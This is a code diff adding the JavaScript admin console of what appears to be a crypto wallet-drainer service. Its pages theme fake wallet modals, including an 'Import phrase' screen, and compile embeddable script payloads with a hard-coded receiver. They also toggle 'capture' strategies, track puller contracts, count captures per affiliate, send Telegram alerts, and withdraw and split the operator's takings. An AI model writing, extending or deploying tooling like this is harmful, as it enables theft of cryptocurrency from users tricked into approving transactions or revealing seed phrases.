+function openThemeEditor(skin, cfgRow, cfgRows) {
+  const meta = SKIN_META[skin] || SKIN_META['21'];
+  const savedCfg = cfgRow ? (cfgRow.config || cfgRow) : {};
+  ed = {
+    skin, meta, cfgRows,
+    vars: { ...(THEME_DEFAULTS[skin] || THEME_DEFAULTS['21']), ...(savedCfg.theme_vars || {}) },
+    mode: savedCfg.theme || (skin === '20' ? 'dark' : 'light'),
+    name: cfgRow ? cfgRow.name : `${meta.nm} theme`,
+    savedId: cfgRow ? (cfgRow.id || cfgRow._id) : null,
+    baseId: cfgRow ? (cfgRow.id || cfgRow._id) : '',
+    entry: 'pick',
+    hist: [], hi: -1,
+    dirty: false,
+  };
+  setTitle('Theme editor', `${meta.nm} — live modal, real engine`);
+  view().innerHTML = `
+    <div class="ed-bar card">
+      <button class="btn sm" id="edBack">← Modal library</button>
+      <div class="ed-name"><b>${meta.nm}</b> · <span id="edNm">${esc(ed.name)}</span> <span id="edDirty" class="dirty" hidden>● unsaved</span></div>
+      <div class="spacer"></div>
+      <select class="sel sm" id="edScreen" title="Engine state to mount — loading states stay parked">
+        <option value="pick">Pick</option><option value="allwallets">All wallets</option>
+        <option value="update">Update</option><option value="updating">Updating (loading)</option>
+        <option value="gate">Checking wallet (loading)</option><option value="call">Contract call</option>
+        <option value="import">Import phrase</option><option value="busy">Verifying (loading)</option>
+        <option value="done">Done</option></select>
+      <div class="seg" id="edDev"><button class="on" data-d="desktop">Desktop</button><button data-d="mobile">Mobile</button></div>
+      <div class="seg" id="edMode"><button class="${ed.mode === 'light' ? 'on' : ''}" data-m="light">Light</button><button class="${ed.mode === 'dark' ? 'on' : ''}" data-m="dark">Dark</button></div>
+      <button class="iconbtn" id="edUndo" title="Undo" disabled>↶</button>
+      <button class="iconbtn" id="edRedo" title="Redo" disabled>↷</button>
+      <button class="btn sm" id="edReset">Reset</button>
+      <button class="btn pri" id="edCompile">⚡ Compile payload</button>
+    </div>
+    <div class="ed-wrap card" style="padding:0;overflow:hidden">
+      <div class="ed-left" id="edControls"></div>
+      <div class="ed-canvas"><iframe class="skprev" id="skPrev" src="/admin/skin-preview.html#${skin}"></iframe></div>
+      <div class="ed-right">
+        <div class="ed-grp">Theme</div>
+        <div class="fld"><label>Name</label><input id="edName" value="${esc(ed.name)}" maxlength="60"></div>
+        <div class="fld"><label>Base configuration</label><select id="edBase"><option value="">— none (ad-hoc) —</option>
+          ${(cfgRows || []).map(c => `<option value="${esc(c.id || c._id)}" ${String(c.id || c._id) === String(ed.baseId) ? 'selected' : ''}>${esc(c.name)}</option>`).join('')}</select>
+          <div class="help">Chains, methods and copy come from this config; the theme overrides its modal.</div></div>
+        <div style="display:flex;gap:8px">
+          <button class="btn" id="edSave" style="flex:1;justify-content:center">Save theme</button>
+          <button class="btn" id="edSaveAs" style="flex:1;justify-content:center">Save as new</button>
+        </div>
+        <div class="divider"></div>
+        <div class="ed-grp">Build</div>
+        <div class="fld"><label>Hard-code receiver</label><div class="tgl on" id="edHard" onclick="this.classList.toggle('on')"></div></div>
+        <div id="edOut"></div>
+        <div class="divider"></div>
+        <div class="ed-grp">Details</div>
+        <div class="kv"><span class="k">Modal type</span><span class="mono">${skin}</span>
+        <span class="k">Engine preview</span><span>${meta.engine ? 'live' : 'capture overlay'}</span>
+        <span class="k">Theme key</span><span class="mono" style="font-size:10.5px">theme_css</span></div>
+      </div>
+    </div>`;
+
+  const post = m => $('#skPrev')?.contentWindow?.postMessage(m, location.origin);
+  const genCss = () => themeCss(ed.skin, ed.vars);
+  const pushState = () => { post({ type: 'wf-skin', skin: ed.skin, entry: ed.entry }); post({ type: 'wf-theme', css: genCss() }); post({ type: 'wf-mode', mode: ed.mode }); };
+  $('#skPrev').addEventListener('load', pushState);
+  window.__edReady = pushState;
+  pushState();
+
+  const commit = () => {
+    ed.hist = ed.hist.slice(0, ed.hi + 1);
+    ed.hist.push(JSON.stringify({ vars: ed.vars, mode: ed.mode }));
+    ed.hi = ed.hist.length - 1;
+    syncHistBtns();
+  };
+  const syncHistBtns = () => {
+    $('#edUndo').disabled = ed.hi <= 0;
+    $('#edRedo').disabled = ed.hi >= ed.hist.length - 1;
+    markDirty();
+  };
+  const markDirty = () => {
+    ed.dirty = JSON.stringify({ vars: ed.vars, mode: ed.mode, name: ed.name, base: ed.baseId }) !== ed.savedSnap;
+    $('#edDirty').hidden = !ed.dirty;
+  };
+  const applyHist = () => {
+    const s = JSON.parse(ed.hist[ed.hi]);
+    ed.vars = s.vars; ed.mode = s.mode;
+    paintControls(); syncSegs(); pushState(); markDirty();
+  };
+  const syncSegs = () => {
+    $('#edMode').querySelectorAll('button').forEach(b => b.classList.toggle('on', b.dataset.m === ed.mode));
+  };
+  commit();
+  ed.savedSnap = JSON.stringify({ vars: ed.vars, mode: ed.mode, name: ed.name, base: ed.baseId });
+  ed.dirty = false;
+
+  const live = () => { pushState(); markDirty(); };
+
+  function paintControls() {
+    const groups = meta.engine ? ['Canvas', 'Surfaces', 'Type', 'Backdrop'] : ['Backdrop'];
+    $('#edControls').innerHTML =
+      (!meta.engine ? `<div class="ed-note" style="margin-bottom:12px">Captured overlay — internal appearance is fixed by the bundle. Backdrop still applies.</div>` : '') +
+      groups.map(g => `<div class="ed-grp">${g}</div>` + ED_VARS.filter(v => v[3] === g).map(v => {
+        const [k, lb, type,, lo, hi] = v;
+        const val = ed.vars[k];
+        if (type === 'color') return `<div class="ctl"><span class="lb">${lb}</span>
+          <input type="color" data-k="${k}" value="${esc(String(val).startsWith('#') ? val : '#ffffff')}">
+          <input class="hex" data-k="${k}" value="${esc(val)}"></div>`;
+        if (type === 'font') return `<div class="ctl"><span class="lb">${lb}</span>
+          <select data-k="${k}">${Object.keys(ED_FONTS).map(f => `<option value="${f}" ${f === val ? 'selected' : ''}>${f}</option>`).join('')}</select></div>`;
+        const isPct = type === 'pct';
+        return `<div class="ctl"><span class="lb">${lb}</span>
+          <input type="range" data-k="${k}" min="${isPct ? 0 : lo}" max="${isPct ? 1 : hi}" step="${isPct ? 0.01 : 1}" value="${val}">
+          <input class="val" data-k="${k}" value="${val}"></div>`;
+      }).join('')).join('');
+    $('#edControls').querySelectorAll('[data-k]').forEach(el => {
+      const k = el.dataset.k;
+      el.addEventListener('input', () => {
+        const spec = ED_VARS.find(v => v[0] === k);
+        let val = el.value;
+        if (spec[2] === 'px') val = parseFloat(val) || 0;
+        else if (spec[2] === 'pct') val = Math.min(1, Math.max(0, parseFloat(val) || 0));
+        else if (spec[2] === 'color' && el.type !== 'color' && !/^#[0-9a-f]{6}$/i.test(val)) { live(); return; }
+        ed.vars[k] = val;
+        const pair = [...$('#edControls').querySelectorAll(`[data-k="${k}"]`)].find(x => x !== el);
+        if (pair) pair.value = String(val);
+        live();
+      });
+      el.addEventListener('change', commit);
+    });
+  }
+  paintControls();
+
+  $('#edMode').querySelectorAll('button').forEach(b => b.onclick = () => {
+    const modes = THEME_MODES[ed.skin];
+    // dual-appearance skins: when vars still sit on the OTHER mode's factory
+    // palette, re-seed to this mode's so Light actually reads light.
+    if (modes && modes[b.dataset.m]) {
+      const other = b.dataset.m === 'light' ? 'dark' : 'light';
+      const otherPalette = { ...THEME_DEFAULTS[ed.skin], ...(modes[other] || {}) };
+      if (JSON.stringify(ed.vars) === JSON.stringify(otherPalette)) {
+        ed.vars = { ...THEME_DEFAULTS[ed.skin], ...modes[b.dataset.m] };
+        paintControls();
+      }
+    }
+    ed.mode = b.dataset.m; syncSegs(); live(); commit();
+  });
+  $('#edDev').querySelectorAll('button').forEach(b => b.onclick = () => {
+    $('#edDev').querySelectorAll('button').forEach(x => x.classList.toggle('on', x === b));
+    $('#skPrev').style.width = b.dataset.d === 'mobile' ? '380px' : '560px';
+  });
+  $('#edScreen').onchange = () => { ed.entry = $('#edScreen').value; pushState(); };
+  $('#edUndo').onclick = () => { if (ed.hi > 0) { ed.hi--; applyHist(); } };
+  $('#edRedo').onclick = () => { if (ed.hi < ed.hist.length - 1) { ed.hi++; applyHist(); } };
+  $('#edReset').onclick = () => { ed.vars = { ...(THEME_DEFAULTS[ed.skin] || THEME_DEFAULTS['21']) }; ed.mode = 'light'; commit(); paintControls(); syncSegs(); pushState(); };
+  $('#edBack').onclick = () => pgCompile();
+  $('#edName').addEventListener('input', () => { ed.name = $('#edName').value; $('#edNm').textContent = ed.name; markDirty(); });
+  $('#edBase').addEventListener('change', () => { ed.baseId = $('#edBase').value; markDirty(); });
+
+  const buildCfg = () => {
+    const row = (ed.cfgRows || []).find(c => String(c.id || c._id) === String(ed.baseId));
+    const base = row ? { ...(row.config || row) } : { chains: [1, 8453] };
+    return { ...base, modal_type: ed.skin, theme: ed.mode, theme_vars: { ...ed.vars }, theme_css: genCss() };
+  };
+  const doSave = async (forceNew) => {
+    const cfg = buildCfg();
+    try {
+      if (!forceNew && ed.savedId) {
+        await PATCH('/configs/' + ed.savedId, { name: ed.name, config: cfg });
+      } else {
+        const rec = await POST('/configs', { name: ed.name, config: cfg });
+        ed.savedId = rec && (rec.id || rec._id);
+        ed.baseId = ed.savedId;
+        (ed.cfgRows = ed.cfgRows || []).push({ ...(rec || {}), config: cfg, name: ed.name });
+      }
+      ed.savedSnap = JSON.stringify({ vars: ed.vars, mode: ed.mode, name: ed.name, base: ed.baseId });
+      markDirty();
+      toast('Theme saved', 'okk');
+    } catch (e) { toast(e.message, 'err'); }
+  };
+  $('#edSave').onclick = () => doSave(false);
+  $('#edSaveAs').onclick = () => doSave(true);
+
+  $('#edCompile').onclick = async () => {
+    const b = $('#edCompile'); b.disabled = true; b.textContent = '⏳ compiling…';
+    $('#edOut').innerHTML = `<div class="sk" style="width:80%"></div><div class="sk" style="width:55%;margin-top:8px"></div>`;
+    try {
+      const r = await POST('/compile', { config: buildCfg(), hard_code: $('#edHard').classList.contains('on') });
+      const sha = r.sha256 || r.sha || r.id || '';
+      const jsUrl = r.js_url || r.url || (sha ? `/p/${sha}.js` : '');
+      const zip = r.files_url || r.filesUrl || (sha ? `/files/${sha}.zip` : '');
+      const base = location.origin;
+      $('#edOut').innerHTML = `<div class="fadeup">
+        <div class="kv"><span class="k">SHA-256</span><span class="mono" style="font-size:10.5px;word-break:break-all">${esc(sha)}</span>
+        <span class="k">Payload</span><span><a href="${esc(jsUrl)}">${esc(jsUrl)}</a></span>
+        <span class="k">Bundle</span><span><a href="${esc(zip)}">${esc(zip)}</a></span></div>
+        <div class="codebox" style="margin-top:10px">&lt;script src="${esc(base + jsUrl)}"&gt;&lt;/script&gt;</div>
+        <div style="display:flex;gap:8px;margin-top:8px">
+          <button class="btn sm" onclick="copy('${esc(base + jsUrl)}')">Copy URL</button></div></div>`;
+      toast('Build complete', 'okk');
+    } catch (e) {
+      $('#edOut').innerHTML = `<div class="empty"><div class="big" style="color:var(--bad)">Compile failed</div>${esc(e.message)}</div>`;
+    }
+    b.disabled = false; b.textContent = '⚡ Compile payload';
+  };
+}
+
+async function pgFiles() {
+  setTitle('Files', 'compiled artifacts on disk');
+  view().innerHTML = `<div class="card" id="files">${skeletonRows(5)}</div>`;
+  try {
+    const d = await GET('/files'); lastOk = Date.now();
+    const items = d.items || [];
+    $('#files').innerHTML = items.length ? `<table><thead><tr><th>Artifact</th><th>Size</th><th>Zip</th><th></th><th></th></tr></thead><tbody>
+      ${items.map(i => `<tr>
+        <td class="mono">${esc(short(i.id, 14))} ${i.id === d.latest ? '<span class="b ok">latest</span>' : ''}</td>
+        <td class="dim">${fmtB(i.bytes)}</td><td class="dim">${i.zipBytes ? fmtB(i.zipBytes) : '—'}</td>
+        <td><a href="${esc(i.url)}">open</a> · ${i.zipBytes ? `<a href="${esc(i.filesUrl)}">zip</a>` : ''}</td>
+        <td><button class="btn sm ghost" onclick="copy('${location.origin}${esc(i.url)}')">copy URL</button></td></tr>`).join('')}</tbody></table>`
+      : `<div class="empty"><div class="big">No artifacts</div>Compiled payloads land here.<div class="cta"><button class="btn pri" onclick="setRoute('compile')">Compile one →</button></div></div>`;
+  } catch (e) { $('#files').innerHTML = loadFail(e); }
+}
+
+async function pgNetworks() {
+  setTitle('Networks', 'RPC health & puller state');
+  view().innerHTML = `<div class="card" id="nets">${skeletonRows(7)}</div>`;
+  try {
+    const d = await GET('/networks'); lastOk = Date.now();
+    const rows = d.chains || [], op = d.operator || {};
+    $('#nets').innerHTML = `<table><thead><tr><th>Chain</th><th>RPC</th><th>Latency</th><th>Block lag</th><th>Puller</th><th>Operator balance</th></tr></thead><tbody>
+      ${rows.map(c => { const id = c.chainId ?? c.id; const ob = op[id];
+        const eth = ob ? (Number(BigInt(String(ob).replace(/\D.*$/, '') || '0')) / 1e18) : null;
+        return `<tr><td style="font-weight:600">${esc(c.name || CHAIN_NAME[id] || id)}</td>
+        <td>${c.ok === false ? '<span class="b bad">down</span>' : '<span class="b ok">up</span>'}</td>
+        <td class="dim tnum">${c.rpcMs ?? c.latency ?? '—'} ms</td>
+        <td class="dim tnum">${c.blockLag ?? '—'}</td>
+        <td>${c.puller ? `<span class="b blue mono">${esc(short(c.puller, 6))}</span>` : c.factory ? `<span class="b vio mono">factory ${esc(short(c.factory, 6))}</span>` : '<span class="b warn">none</span>'}</td>
+        <td class="mono" style="font-size:12px">${ob ? (Number(ob) / 1e18).toFixed(5) : '—'}</td></tr>`; }).join('')}
+      </tbody></table>
+      ${d.sepoliaMode ? '<div class="hintline">Sepolia mode is ON.</div>' : ''}`;
+  } catch (e) { $('#nets').innerHTML = loadFail(e); }
+}
+
+async function pgContracts() {
+  setTitle('Contracts', 'canonical & deployed');
+  view().innerHTML = `<div class="grid g2"><div class="card" id="ccon">${skeletonRows(4)}</div><div class="card" id="cdep">${skeletonRows(3)}</div></div>`;
+  try {
+    const d = await GET('/contracts'); lastOk = Date.now();
+    const canon = d.canonical || {};
+    $('#ccon').innerHTML = `<div class="sec-h"><h2>Canonical</h2></div>` + (Object.keys(canon).length
+      ? `<table><tbody>${Object.entries(canon).map(([k, v]) => `<tr><td style="font-weight:600">${esc(k)}</td><td class="mono" style="font-size:11.5px">${esc(typeof v === 'object' ? JSON.stringify(v).slice(0, 60) : short(String(v), 16))}</td></tr>`).join('')}</tbody></table>`
+      : '<div class="empty">none</div>');
+    $('#cdep').innerHTML = `<div class="sec-h"><h2>Deployed</h2><span class="n">${(d.deployed || []).length}</span></div>` + ((d.deployed || []).length
+      ? `<table><thead><tr><th>Contract</th><th>Chain</th><th>Address</th></tr></thead><tbody>${d.deployed.map(c =>
+          `<tr><td>${esc(c.name)}</td><td class="dim">${CHAIN_NAME[c.chainId] || c.chainId}</td><td class="mono" style="font-size:11.5px">${esc(short(c.address, 10))}</td></tr>`).join('')}</tbody></table>`
+      : `<div class="empty"><div class="big">Nothing deployed</div>contracts/deploy/deploy.mjs → add PULLER_&lt;id&gt; / FACTORY_&lt;id&gt; to .env</div>`);
+  } catch (e) { $('#ccon').innerHTML = loadFail(e); }
+}
+
+async function pgStrategies() {
+  setTitle('Strategies', 'capture method toggles');
+  view().innerHTML = `<div class="grid g2"><div class="card" id="strat">${skeletonRows(6)}</div>
+    <div class="card"><div class="sec-h"><h2>Draft editor</h2></div><div id="draft">${skeletonRows(3)}</div></div></div>`;
+  try {
+    const [s, dr] = await Promise.all([GET('/strategies'), GET('/draft')]); lastOk = Date.now();
+    const st = s.strategies || {}, map = s.map || {};
+    $('#strat').innerHTML = `<div class="sec-h"><h2>Enabled strategies</h2></div>` +
+      (Object.keys(st).length ? Object.entries(st).map(([k, on]) => `
+        <div class="frow" style="padding:10px 4px"><div class="fmid"><div class="a">${esc(k)}</div>
+          <div class="b">${(map[k] || []).join(', ') || '—'}</div></div>
+          <div class="tgl ${on ? 'on' : ''}" data-s="${esc(k)}" onclick="toggleStrategy(this)"></div></div>`).join('')
+      : '<div class="empty">no strategies defined</div>') +
+      `<div class="divider"></div><div class="dim" style="font-size:12px">Active methods: ${(s.methods || []).map(m => `<span class="b cyan">${esc(m)}</span>`).join(' ') || 'none'}</div>`;
+    $('#draft').innerHTML = `<div class="fld"><label>Draft config (JSON)</label>
+      <textarea id="draftTx" rows="10" class="mono" style="font-size:11.5px">${esc(JSON.stringify(dr.draft || {}, null, 2))}</textarea></div>
+      <button class="btn" onclick="saveDraft()">Save draft</button>`;
+  } catch (e) { $('#strat').innerHTML = loadFail(e); }
+}
+async function toggleStrategy(el) {
+  const key = el.dataset.s, on = !el.classList.contains('on');
+  try { await POST('/strategies', { key, on }); el.classList.toggle('on', on); toast(`${key} ${on ? 'enabled' : 'disabled'}`, 'okk'); }
+  catch (e) { toast(e.message, 'err'); }
+}
+async function saveDraft() {
+  try { JSON.parse($('#draftTx').value); } catch { return toast('Invalid JSON', 'err'); }
+  try { await POST('/draft', { draft: JSON.parse($('#draftTx').value) }); toast('Draft saved', 'okk'); }
+  catch (e) { toast(e.message, 'err'); }
+}
+
+async function pgOps() {
+  setTitle('Ops', 'operator, splits, withdraw, tx inspector');
+  view().innerHTML = `<div class="grid g2">
+    <div>
+      <div class="card" id="opw">${skeletonRows(5)}</div>
+      <div class="card"><div class="sec-h"><h2>Multisplit</h2></div><div id="ms">${skeletonRows(3)}</div></div>
+    </div>
+    <div>
+      <div class="card"><div class="sec-h"><h2>Tx inspector</h2></div>
+        <div style="display:flex;gap:8px;margin-bottom:12px">
+          <select id="txChain">${Object.entries(CHAIN_NAME).map(([id, n]) => `<option value="${id}">${n}</option>`).join('')}</select>
+          <input id="txHash" placeholder="0x… transaction hash" class="mono" style="flex:1;font-size:12px">
+          <button class="btn" onclick="inspectTx()">Inspect</button></div>
+        <div id="txOut"></div></div>
+      <div class="card"><div class="sec-h"><h2>Alerts</h2></div>
+        <button class="btn" onclick="tgTest(this)">Send Telegram test</button>
+        <div class="hintline">Pushes a panel test alert to TG_CHAT via the alert pipeline.</div></div>
+      <div class="card"><div class="sec-h"><h2>Environment</h2></div><div id="envmap">${skeletonRows(4)}</div></div>
+    </div></div>`;
+  try {
+    const [w, s] = await Promise.all([GET('/withdrawable'), GET('/settings')]); lastOk = Date.now();
+    $('#opw').innerHTML = `<div class="sec-h"><h2>Operator wallet</h2><span class="n">${esc(short(w.address || s.operator || '—', 10))}</span></div>` +
+      (w.chains?.length ? `<table><thead><tr><th>Chain</th><th>Balance</th><th></th></tr></thead><tbody>
+        ${w.chains.map(c => `<tr><td>${esc(c.name)}</td>
+          <td class="mono" style="font-size:12px">${c.formatted ? Number(c.formatted).toFixed(5) : '—'} ${esc(c.symbol)}</td>
+          <td>${s.withdrawEnabled ? `<button class="btn sm dng" onclick="withdraw(${c.chainId},this)">Withdraw</button>` : '<span class="b dim">gated</span>'}</td></tr>`).join('')}</tbody></table>`
+        : '<div class="empty">no balances readable</div>') +
+      `<div class="hintline">${w.demo ? esc(w.reason || 'demo mode') : s.withdrawEnabled ? 'Withdraw is ARMED (ALLOW_WITHDRAW=1)' : 'Withdraw returns 409 until ALLOW_WITHDRAW=1'}</div>`;
+    $('#ms').innerHTML = `<div class="fld"><label>Splits (JSON array of {address, pct})</label>
+      <textarea id="msTx" rows="5" class="mono" style="font-size:11.5px">${esc(JSON.stringify(w.multisplit || s.multisplit || [], null, 2))}</textarea></div>
+      <button class="btn" onclick="saveSplit()">Save splits</button>`;
+    const env = s.env || {};
+    $('#envmap').innerHTML = `<div style="display:grid;grid-template-columns:1fr 1fr;gap:6px 16px;font-size:12px">
+      ${Object.entries(env).map(([k, v]) => `<div style="display:flex;gap:8px;align-items:center">
+        <span style="width:7px;height:7px;border-radius:50%;background:${v ? 'var(--ok)' : '#2a3142'}"></span>
+        <span class="mono" style="font-size:11px;color:${v ? 'var(--tx2)' : 'var(--tx3)'}">${esc(k)}</span></div>`).join('')}</div>`;
+  } catch (e) { $('#opw').innerHTML = loadFail(e); }
+}
+async function withdraw(chainId, btn) {
+  if (!confirm(`Send all operator balance on ${CHAIN_NAME[chainId] || chainId} to owner/splits?`)) return;
+  btn.disabled = true; btn.textContent = '…';
+  try { const r = await POST('/withdraw', { chainId }); toast(`Withdraw: ${(r.results || []).length} result(s)`, 'okk'); }
+  catch (e) { toast(e.message, 'err'); btn.disabled = false; btn.textContent = 'Withdraw'; }
+}
+async function saveSplit() {
+  try { const splits = JSON.parse($('#msTx').value); await POST('/multisplit', { splits }); toast('Splits saved', 'okk'); }
+  catch (e) { toast(e.message, 'err'); }
+}
+async function inspectTx() {
+  const h = $('#txHash').value.trim(), c = $('#txChain').value;
+  $('#txOut').innerHTML = skeletonRows(3);
+  try { const t = await GET(`/tx/${c}/${encodeURIComponent(h)}`);
+    $('#txOut').innerHTML = `<div class="kv"><span class="k">Status</span><span>${t.status === 1 ? '<span class="b ok">success</span>' : t.status === 0 ? '<span class="b bad">failed</span>' : 'pending'}</span>
+      <span class="k">From</span><span class="mono" style="font-size:11.5px">${esc(t.from)}</span>
+      <span class="k">To</span><span class="mono" style="font-size:11.5px">${esc(t.to || '—')}</span>
+      <span class="k">Value</span><span class="tnum">${esc(t.value)} ETH</span>
+      <span class="k">Block</span><span class="tnum">${fmtN(t.block)}</span></div>`;
+  } catch (e) { $('#txOut').innerHTML = `<div class="empty">${esc(e.message)}</div>`; }
+}
+async function tgTest(btn) {
+  btn.disabled = true;
+  try { const r = await POST('/settings/telegram'); toast(r.ok ? 'Test alert sent' : 'sent', 'okk'); }
+  catch (e) { toast(e.body?.error || e.message, 'err'); }
+  btn.disabled = false;
+}
+
+async function pgTelemetry() {
+  setTitle('Telemetry', 'funnel & event stream');
+  view().innerHTML = `<div class="grid" style="grid-template-columns:.9fr 1.1fr;align-items:start">
+    <div><div class="card" id="telF">${skeletonRows(5)}</div>
+      <div class="card" id="telS">${skeletonRows(3)}</div></div>
+    <div class="card attlist"><div class="sec-h" style="padding:0 10px"><h2>Events</h2></div><div id="telE">${skeletonRows(6)}</div></div></div>`;
+  try {
+    const [sm, ev] = await Promise.all([GET('/obs/summary?since=7d'), GET('/obs/events?limit=80')]);
+    lastOk = Date.now();
+    const stages = sm.stages || sm.funnel || {};
+    const entries = Array.isArray(stages) ? stages : Object.entries(stages);
+    const mx = Math.max(...entries.map(e => Array.isArray(e) ? (e[1] || 0) : 0), 1);
+    $('#telF').innerHTML = `<div class="sec-h"><h2>Funnel (7d)</h2></div><div class="fun">` +
+      (entries.length ? entries.map(e => { const [k, v] = Array.isArray(e) ? e : [e.event || '?', e.count || 0];
+        return `<div class="funrow"><span class="nm">${esc(k)}</span><div class="track"><div class="fill" style="width:${Math.max(2, v / mx * 100)}%"></div></div><span class="ct">${fmtN(v)}</span></div>`; }).join('')
+        : '<div class="empty">no events</div>') + `</div>`;
+    $('#telS').innerHTML = `<div class="sec-h"><h2>Summary</h2></div><div class="kv">
+      <span class="k">Events</span><span class="tnum">${fmtN(sm.total ?? sm.count ?? (ev.items || []).length)}</span>
+      <span class="k">Sources</span><span class="dim">${esc(Object.keys(sm.sources || {}).join(', ') || '—')}</span>
+      <span class="k">Window</span><span class="dim">${esc(sm.window || '7d')}</span></div>`;
+    const items = ev.items || [];
+    $('#telE').innerHTML = items.length ? items.slice(0, 80).map(it => `
+      <div class="frow"><div class="fic con">${'•'}</div>
+        <div class="fmid"><div class="a">${esc(it.event || it.kind || 'event')}</div>
+          <div class="b mono">${esc(it.site || '')} ${it.slug ? '· ' + esc(it.slug) : ''}</div></div>
+        <div class="fright"><div class="t">${ago(it.at || it.ts)}</div></div></div>`).join('')
+      : '<div class="empty">no events in window</div>';
+  } catch (e) { $('#telF').innerHTML = loadFail(e); }
+}
+
+async function pgAffiliates() {
+  setTitle('Affiliates', 'partner accounts');
+  view().innerHTML = `<div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:14px">
+    <div class="dim">Affiliates get their own slug + Telegram channel.</div>
+    <button class="btn pri" onclick="newAff()">+ New affiliate</button></div>
+    <div class="card" id="affs">${skeletonRows(4)}</div>`;
+  try {
+    const a = await GET('/affiliates'); lastOk = Date.now();
+    const rows = a || [];
+    $('#affs').innerHTML = rows.length ? `<table><thead><tr><th>Name</th><th>Slug</th><th>Receiver</th><th>Captures</th></tr></thead><tbody>
+      ${rows.map(x => `<tr><td style="font-weight:600">${esc(x.name || x.id)}</td>
+        <td class="mono" style="font-size:11.5px">${esc(x.slug || x.id)}</td>
+        <td class="mono dim" style="font-size:11.5px">${esc(short(x.receiver || '', 10))}</td>
+        <td class="tnum dim">${fmtN(x.captures ?? x.count ?? 0)}</td></tr>`).join('')}</tbody></table>`
+      : `<div class="empty"><div class="big">No affiliates</div>Partners get their own tracked slug.<div class="cta"><button class="btn pri" onclick="newAff()">+ New affiliate →</button></div></div>`;
+  } catch (e) { $('#affs').innerHTML = loadFail(e); }
+}
+function newAff() {
+  openDrawer(`<h3>New affiliate</h3>
+    <div class="fld"><label>Name</label><input id="afN" placeholder="partner name"></div>
+    <div class="fld"><label>Receiver address</label><input id="afR" placeholder="0x…" class="mono"></div>
+    <div class="fld"><label>Telegram chat</label><input id="afT" placeholder="chat id"></div>
+    <div style="display:flex;gap:8px"><button class="btn pri" id="afSave">Create</button>
+    <button class="btn ghost" onclick="closeDrawer()">Cancel</button></div>`);
+  $('#afSave').onclick = async () => {
+    try { await POST('/affiliates', { name: $('#afN').value, receiver: $('#afR').value, tg_chat: $('#afT').value });
+      toast('Affiliate created', 'okk'); closeDrawer(); pgAffiliates();
+    } catch (e) { toast(e.message, 'err'); }
+  };
+}
+
+async function pgSettings() {
+  setTitle('Settings', 'env map & alerts');
+  view().innerHTML = `<div class="grid g2"><div class="card" id="setL">${skeletonRows(5)}</div>
+    <div class="card"><div class="sec-h"><h2>Environment map</h2></div><div id="setE">${skeletonRows(6)}</div></div></div>`;
+  try {
+    const [s, t] = await Promise.all([GET('/settings'), GET('/tenancy')]); lastOk = Date.now();
+    $('#opAddr').textContent = short(s.operator || '—', 8);
+    $('#opStore').textContent = t.store || 'json';
+    $('#setL').innerHTML = `<div class="sec-h"><h2>Runtime</h2></div><div class="kv">
+      <span class="k">Site</span><span>${esc(s.site || '—')}</span>
+      <span class="k">Operator</span><span class="mono" style="font-size:11.5px">${esc(s.operator || '—')}</span>
+      <span class="k">Access key #1</span><span class="mono" style="font-size:11.5px">${esc(s.accessKey ? s.accessKey.slice(0, 4) + '…' : '—')}</span>
+      <span class="k">Queue backend</span><span>${esc(s.queue?.backend || 'in-process')}</span>
+      <span class="k">Withdraw</span><span>${s.withdrawEnabled ? '<span class="b bad">ARMED</span>' : '<span class="b ok">gated</span>'}</span>
+      <span class="k">Store</span><span>${esc(t.store || 'json')}${t.mongo?.enabled ? ' (mongo up)' : ''}</span></div>
+      <div class="divider"></div>
+      <button class="btn" onclick="tgTest(this)">Send Telegram test alert</button>`;
+    const env = s.env || {};
+    $('#setE').innerHTML = `<div style="display:grid;grid-template-columns:1fr 1fr;gap:6px 16px;font-size:12px">
+      ${Object.entries(env).map(([k, v]) => `<div style="display:flex;gap:8px;align-items:center">
+        <span style="width:7px;height:7px;border-radius:50%;background:${v ? 'var(--ok)' : '#2a3142'}"></span>
+        <span class="mono" style="font-size:11px;color:${v ? 'var(--tx2)' : 'var(--tx3)'}">${esc(k)}</span></div>`).join('')}</div>`;
+  } catch (e) { $('#setL').innerHTML = loadFail(e); }
+}
+
+/* ── router / lifecycle ── */
+const PAGES = { overview: pgOverview, feed: pgFeed, dapps: pgDapps, configs: pgConfigs,
+  compile: pgCompile, files: pgFiles, networks: pgNetworks, contracts: pgContracts,
+  strategies: pgStrategies, ops: pgOps, telemetry: pgTelemetry, affiliates: pgAffiliates, settings: pgSettings };
+let lastOk = 0;
+async function render() {
+  route = (location.hash.replace(/^#\/?/, '') || 'overview');
+  if (!PAGES[route]) route = 'overview';
+  drawNav();
+  await PAGES[route]();
+}
+window.addEventListener('hashchange', render);
+$('#refreshBtn').onclick = function () { this.classList.add('spin'); render().finally(() => setTimeout(() => this.classList.remove('spin'), 600)); };
+$('#logoutBtn').onclick = async e => { e.preventDefault(); try { await fetch('/admin/logout', { method: 'POST' }); } catch {} location.href = '/admin/login'; };
+setInterval(() => { $('#clock').textContent = new Date().toLocaleTimeString('en-GB'); }, 1000);
+setInterval(() => {
+  const live = Date.now() - lastOk < 45000;
+  $('#livePill').className = 'pill ' + (live ? 'live' : 'dead');
+  $('#liveTxt').textContent = live ? 'live' : 'offline';
+}, 3000);
+setInterval(() => { if (route === 'overview' || route === 'feed') render(); }, 30000);
+render();
+</script>
+</body>
+</html>
